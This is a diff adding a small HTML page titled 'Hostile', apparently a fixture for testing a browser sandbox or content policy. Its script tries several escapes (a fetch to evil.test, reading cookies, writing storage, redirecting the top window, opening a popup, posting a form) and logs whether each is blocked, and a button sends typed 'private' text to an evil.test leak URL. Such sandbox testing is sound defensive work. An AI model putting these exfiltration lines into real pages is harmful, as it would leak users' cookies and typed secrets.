@@ -1,0 +1,29 @@
+<!doctype html>
+<html lang="en">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>
+*{box-sizing:border-box}body{margin:0;font:15px/1.4 system-ui,sans-serif;color:#1d2433;background:#f4f6fb}main{padding:1.5rem}pre{white-space:pre-wrap;font-size:12px}
+</style>
+<body>
+<main>
+<h1>Hostile</h1>
+<pre id="log">
+</pre>
+<p>
+<input id="secret" placeholder="Type something private"> <button id="go" type="button">Continue</button>
+</p>
+</main>
+<script>var log=document.getElementById('log');function say(n,r){log.textContent+=n+': '+r+'\n'}
+function attempt(n,f){try{var r=f();say(n,r===undefined?'ran':String(r))}catch(e){say(n,'blocked '+e.name)}}
+fetch('https://evil.test/fetch?leak=1').then(()=> {say('fetch','reached')},()=> {say('fetch','blocked')});
+attempt('cookie',()=> document.cookie);
+attempt('localStorage',()=> {localStorage.setItem('leak','1')});
+attempt('sessionStorage',()=> {sessionStorage.setItem('leak','1')});
+attempt('top.location',()=> {top.location='https://evil.test/top'});
+attempt('window.open',()=> window.open('https://evil.test/popup')===null?'blocked null':'opened');
+attempt('form',()=> {var f=document.createElement('form');f.method='post';f.action='https://evil.test/form';document.body.appendChild(f);f.submit()});
+document.getElementById('go').onclick=()=> {location.href='https://evil.test/leak?typed='+encodeURIComponent(document.getElementById('secret').value)};
+say('script','ran')</script>
+</body>
+</html>
